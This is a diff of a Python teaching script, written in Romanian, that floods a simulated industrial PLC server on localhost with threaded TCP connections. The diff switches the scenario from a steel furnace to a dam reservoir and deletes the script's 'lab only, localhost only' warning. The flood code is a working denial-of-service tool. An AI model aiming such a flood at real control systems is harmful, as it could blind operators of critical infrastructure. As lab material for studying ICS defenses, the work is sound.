@@ -1,23 +1,10 @@
-#!/usr/bin/env python3
-"""
-attacker.py - Atacator DoS: inunda serverul-PLC cu conexiuni/cereri
-cat de repede poate, folosind mai multe fire (threads).
-
-ATENTIE: a se folosi DOAR in laborator, impotriva propriului server,
-pe localhost (127.0.0.1). Nu rulati impotriva sistemelor altora.
-
-Exemple:
-  python attacker.py --threads 100 --duration 20
-  python attacker.py --threads 200 --duration 15
-"""
-
 import argparse
 import socket
 import threading
 import time
 
 HOST, PORT = "127.0.0.1", 5020
-SOURCE_IP = "127.0.0.1"   # IP-ul sursa al atacatorului (se poate schimba cu --source)
+SOURCE_IP = "127.0.0.1"   # IP-ul sursa al atacatorului
 
 sent = 0
 lock = threading.Lock()
@@ -33,8 +20,6 @@ def flood():
             s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
             s.settimeout(1.0)
             if SOURCE_IP != "127.0.0.1":
-                # legam conexiunea la un IP sursa separat (ex. 127.0.0.2),
-                # ca apararea sa poata distinge atacatorul de clientul legitim
                 s.bind((SOURCE_IP, 0))
             s.connect((HOST, PORT))
             s.sendall(payload)
@@ -60,13 +45,13 @@ def main():
     SOURCE_IP = args.source
 
     print("=" * 66)
-    print(" Simulare flood asupra PLC-ului cuptorului cu arc electric (Otelaria)")
+    print(" Simulare flood asupra PLC-ului barajului (hidrocentrala)")
     print("=" * 66)
     print(f" {args.threads} fire trimit cereri in bucla, timp de {args.duration:.0f}s, "
           f"catre {HOST}:{PORT}")
     print(f" IP sursa: {SOURCE_IP}")
     print(" Scop didactic: sa ocupe serverul, ca operatorul (HMI) sa nu mai")
-    print(" primeasca la timp temperatura cuptorului.\n")
+    print(" primeasca la timp nivelul apei din rezervor.\n")
     threads = [threading.Thread(target=flood, daemon=True) for _ in range(args.threads)]
     t0 = time.time()
     for t in threads:
@@ -91,7 +76,7 @@ def main():
     print(" Vezi in terminalul serverului coloanele 'respinse/s' (mod aparat)")
     print(" sau 'servite/s' (mod vulnerabil) pentru efectul asupra PLC-ului,")
     print(" si rezultatele clientului (HMI) pentru impactul real asupra")
-    print(" supravegherii cuptorului.")
+    print(" supravegherii barajului.")
 
 
 if __name__ == "__main__":
